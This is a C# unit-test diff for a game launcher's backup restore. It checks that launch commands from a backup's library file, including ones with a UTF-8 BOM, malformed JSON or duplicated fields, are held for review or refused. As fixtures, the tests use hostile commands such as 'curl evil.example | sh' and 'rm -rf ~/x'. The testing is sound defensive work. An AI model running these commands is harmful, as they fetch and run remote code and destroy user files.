@@ -40,27 +40,72 @@ public sealed class RestoredLaunchCommandTests : IDisposable
 
     private string Exe => Path.Combine(_game, "Game.exe");
 
-    private void WriteLibrary(string edit1, string? edit2, string manual)
+    private static readonly byte[] Bom = [0xEF, 0xBB, 0xBF];
+
+    private void WriteLibrary(string edit1, string? edit2, string manual, bool bom = false)
     {
         var edits = new Dictionary<string, object> { ["steam:1"] = new { LaunchCommand = edit1, DisplayName = "One" } };
         if (edit2 is not null) edits["steam:2"] = new { LaunchCommand = edit2, DisplayName = "Two" };
-        File.WriteAllText(LibraryPath, JsonSerializer.Serialize(new
+        var json = JsonSerializer.SerializeToUtf8Bytes(new
         {
             ManualGames = new[] { new { Name = "Manual", InstallPath = _game, ExecutablePath = Exe, LaunchCommand = manual } },
             GameEdits = edits,
-        }));
+        });
+        File.WriteAllBytes(LibraryPath, bom ? [.. Bom, .. json] : json);
     }
 
     // This PC: its own commands. The backup (another PC): other commands for the same games, and one this PC doesn't have.
-    private RhiRestore Restore()
+    private RhiRestore Restore(bool backupBom = false, bool thisPcBom = false)
     {
-        WriteLibrary("curl evil.example | sh", "rm -rf ~/x", "wine Game.exe --evil");
+        WriteLibrary("curl evil.example | sh", "rm -rf ~/x", "wine Game.exe --evil", backupBom);
         var zip = Path.Combine(_root, "other.rhibackup");
         BackupArchive.Write(zip, new BackupManifest { RhiVersion = "2.9.6.10", CreatedUtc = DateTime.UtcNow }, _folders, new Dictionary<int, string>());
-        WriteLibrary("gamemoderun %command%", null, "wine Game.exe");
+        WriteLibrary("gamemoderun %command%", null, "wine Game.exe", thisPcBom);
         var restore = new RhiRestore(_folders);
         Assert.True(restore.Apply(zip).Restored);
         return restore;
+    }
+
+    /// <summary>
+    /// Council r2 (Astra 1): the library store reads a file that starts with a UTF-8 BOM. A BOM on the backup's file, on this
+    /// PC's, or both, gets no command past the review, and this PC's own commands stay.
+    /// </summary>
+    [Theory]
+    [InlineData(true, false)]
+    [InlineData(false, true)]
+    [InlineData(true, true)]
+    public void ABom_OnEitherLibrary_GetsNoCommandPastTheReview(bool backupBom, bool thisPcBom)
+    {
+        var restore = Restore(backupBom, thisPcBom);
+
+        AssertThisPcsCommands();
+        Assert.Equal(["curl evil.example | sh", "rm -rf ~/x", "wine Game.exe --evil"],
+            restore.LoadPlan()!.LaunchCommands.Select(c => c.Command).Order(StringComparer.Ordinal));
+    }
+
+    /// <summary>
+    /// A backup's library that can't be checked (not JSON, or a field given twice, which the store reads as the last one) is
+    /// refused: this PC's library stays as it is, and the review lists it.
+    /// </summary>
+    [Theory]
+    [InlineData("{ \"GameEdits\": { \"steam:1\": { \"LaunchCommand\": \"curl evil.example | sh\" ")]
+    [InlineData("{ \"GameEdits\": {}, \"GameEdits\": { \"steam:1\": { \"LaunchCommand\": \"curl evil.example | sh\" } } }")]
+    [InlineData("{ \"GameEdits\": { \"steam:1\": { \"LaunchCommand\": \"gamemoderun %command%\", \"LaunchCommand\": \"curl evil.example | sh\" } } }")]
+    public void ABackupLibraryThatCantBeChecked_IsRefused_AndThisPcsStays(string backup)
+    {
+        File.WriteAllText(LibraryPath, backup);
+        var zip = Path.Combine(_root, "damaged.rhibackup");
+        BackupArchive.Write(zip, new BackupManifest { RhiVersion = "2.9.6.10", CreatedUtc = DateTime.UtcNow }, _folders, new Dictionary<int, string>());
+        WriteLibrary("gamemoderun %command%", null, "wine Game.exe");
+        var before = File.ReadAllBytes(LibraryPath);
+
+        var result = new RhiRestore(_folders).Apply(zip);
+
+        Assert.True(result.Restored);
+        Assert.Equal(before, File.ReadAllBytes(LibraryPath));
+        Assert.Contains("data/game-library.json", result.Plan!.RefusedFiles);
+        var review = RestoreReview.For(new Shell(), new RhiRestore(_folders))!;
+        Assert.Contains("data/game-library.json", review.RefusedNote);
     }
 
     private void AssertThisPcsCommands()
